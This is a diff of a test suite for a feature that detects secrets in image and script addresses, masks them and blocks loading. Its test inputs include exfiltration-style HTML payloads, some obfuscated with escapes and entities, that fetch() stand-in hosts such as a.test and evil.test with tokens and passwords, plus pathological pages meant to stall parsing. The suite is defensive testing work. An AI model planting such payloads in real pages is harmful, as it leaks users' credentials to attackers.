+    ["a name with a letter in codes in codes", (k) => `<script>const k="${k}"; fetch("https://a.test/?tok${five("e")}n=${NAMED}")</script>`],
+    ["an escape that another one writes", (k) => `<img src="https://a.test/?${k}&\\x67hp_${k.slice(4)}&\\x5cx67hp_${k.slice(4)}">`],
+    ["a short value with a name", (k) => `<script>const k="${k}"; fetch("https://a.test/?passwd=${NAMED.slice(0, 8)}9")</script>`],
+    ["codes that write an escape, in an address that is a script", (k) => `<iframe src="javascript:void fetch('https://a.test/?${k}&to%6be%5Cu%7B6e%7D=${NAMED.slice(0, 7)}%5Cu%7B75%7De1234567890')"></iframe>`],
+    ["the same in a page of a \`data:\`", (k) => `<iframe src="data:text/html,<script>fetch('https://a.test/?${k}&to%6be%5Cu%7B6e%7D=${NAMED.slice(0, 7)}%5Cu%7B75%7De1234567890')</script>"></iframe>`],
+    ["an escape in the script of a page in the page", (k) => `<iframe srcdoc="<script>k='${k}';fetch('https://a.test/tok\\x65n=${NAMED}')</script>"></iframe>`],
+    ["entities that write an escape, in a page in the page", (k) => `<iframe srcdoc="<script>fetch('https://a.test/?${k}&toke&#92;x6e=${NAMED}')</script>"></iframe>`],
+    ["a line break in the key", (k) => `<script>const k="${k}"</script><svg><animate to="https://a.test/${k.slice(0, 14)}&#10;${k.slice(14)}"/></svg><img srcset="https://a.test/?token=${NAMED}">`],
+  ])("no key is in clear in an address that is listed beside another: %s", (_name, write) => {
+    const key = newKey();
+    const container = open(write(key));
+    const words = `${container.innerHTML} ${heldText(write(key))}`;
+    expect(shownIn(container).buttons).toBe(1);
+    expect([NAMED.slice(0, 8), NAMED.slice(-8), key.slice(4, 12)].filter((part) => words.includes(part))).toEqual([]);
+    // Nor in the letters of an escape.
+    expect(words).not.toMatch(/plainva|1234567890/);
+  });
+
+  it("a key that is found only when another one is out is masked, and the address is still shown", () => {
+    const key = newKey();
+    const page = `<img src="https://a.test/?${key}&\\x67hp_${key.slice(4)}&\\x5cx67hp_${key.slice(4)}">`;
+    expect(shownIn(open(page)).addresses).toEqual(["https://a.test/?[hidden secret]&[hidden secret]&[hidden secret]"]);
+  });
+
+  it("a password that this session knows, with a bar in it, is not in the site and the path", () => {
+    const vault = createSecretVault();
+    vault.scrub(["pass", "word: Qw3rtyUI9x/Zx8cvBNm7Lk"].join(""));
+    setSecretFinder(vault.around);
+    const container = open(`<img src="https://Qw3rtyUI9x/Zx8cvBNm7Lk">`);
+    expect(shownIn(container)).toMatchObject({ addresses: ["[hidden secret]"], more: [OTHERS] });
+  });
+
+  it("two keys that share letters leave no part of one", () => {
+    const [first, second] = ["x".repeat(16), "Qw3rtyuiopas"];
+    const container = open(`<img src="https://a.test/Bearer%20${first}token=${second}/b">`);
+    expect(container.innerHTML).not.toContain(second.slice(0, 8));
+    expect(shownIn(container).addresses[0]).toMatch(/^https:\/\/a\.test\//);
+  });
+
+  it("a site longer than any is cut at its start, and each address reads from the left", () => {
+    const site = `${"b.".repeat(140)}evil.test`;
+    const container = open(`<img src="https://${site}/${newKey()}">`);
+    expect(shownIn(container).addresses).toEqual([`https://…${site.slice(-253)}/[hidden secret]`]);
+    expect(Array.from(container.querySelectorAll("code"), (el) => el.dir)).toEqual(["ltr"]);
+  });
+
+  it("a site with as many letters as a page can have is read, and only the addresses that are shown are written", () => {
+    const image = `<img src="https://${"a".repeat(8_000_000)}/@b.test/${newKey()}">`;
+    expect(shownIn(open(image)).buttons).toBe(1);
+    cleanup();
+    const real = URL;
+    const parsed: string[] = [];
+    vi.stubGlobal("URL", class extends real { constructor(...args: ConstructorParameters<typeof URL>) { super(...args); parsed.push(String(args[0])); } });
+    try {
+      const key = newKey();
+      const finding = open(Array.from({ length: 400 }, (_, i) => `<img src="https://s${i}.test/${key}">`).join(""));
+      expect(shownIn(finding)).toMatchObject({ more: ["And 395 more."] });
+      const times = (i: number) => parsed.filter((address) => address === `https://s${i}.test/${key}`).length;
+      expect(times(399)).toBeLessThan(times(0));
+    } finally {
+      vi.unstubAllGlobals();
+    }
+  });
+
+  it.each<[string, (k: string) => string]>([
+    ["many addresses that nothing closes", (k) => `<style>${"p{background:url(https://a.test/ ".repeat(20_000)} ${k}</style>`],
+    ["one with many spaces", (k) => `<script>fetch("https://a.test/${" a".repeat(45_000)}"); const k = "${k}"</script>`],
+    ["codes in codes", (k) => `<img src="https://a.test/${"%25".repeat(100_000)}41${k}">`],
+    ["many keys", () => `<img src="https://a.test/${Array.from({ length: 2000 }, newKey).join("/")}">`],
+  ])("a page cannot make the list take for ever: %s", (_name, write) => {
+    const page = write(newKey());
+    const start = performance.now();
+    expect(shownIn(open(page)).buttons).toBe(1);
+    expect(performance.now() - start).toBeLessThan(5000);
+  });
+
+  it("a page with many relative addresses and codes is read for a base only once", () => {
+    const page = `<p>${"&nbsp;&#98;%62".repeat(20_000)}</p>${`<img srcset="a/${newKey()} 2x">`.repeat(50)}`;
+    const start = performance.now();
+    expect(shownIn(open(page)).addresses).toEqual(["./a/[hidden secret]"]);
+    expect(performance.now() - start).toBeLessThan(5000);
+  });
+
+  it("a diagram of a document names no site, also with a whole address, and says that there may be others", async () => {
+    for (const source of ["https#58;//evil.test/?(https://bank.test/KEY", "https://bank.test/KEY", "KEY"]) {
+      const key = newKey();
+      const page = show(await markdown(`\`\`\`mermaid\nflowchart LR\nA@{ img: "${source.replace("KEY", key)}" }\n\`\`\``));
+      await waitFor(() => expect(page.notices()).toHaveLength(1));
+      namesNone(page.article());
+      expect(drawn.mermaid).toEqual([]);
+      cleanup();
+    }
+  });
+
+  it("a document has the same list, and it follows the language with the focus in its place", async () => {
+    const addresses = [1, 2].map((i) => `https://n${i}.test/${newKey()}`);
+    const page = show(await markdown(`<img srcset="${addresses[0]} 1x, ${addresses[1]} 2x">`));
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    const both = [1, 2].map((i) => `https://n${i}.test/[hidden secret]`);
+    expect(shownIn(page.article())).toEqual({ text: MANY, addresses: both, more: [], buttons: 1 });
+    page.button().focus();
+    switchLocale("pt-BR");
+    flush();
+    expect(page.notices()[0]!.textContent).toBe("Não carregado: estes endereços têm uma senha ou chave.https://n1.test/[segredo oculto]https://n2.test/[segredo oculto]Carregar mesmo assim");
+    expect(document.activeElement).toBe(page.button());
   });
 });
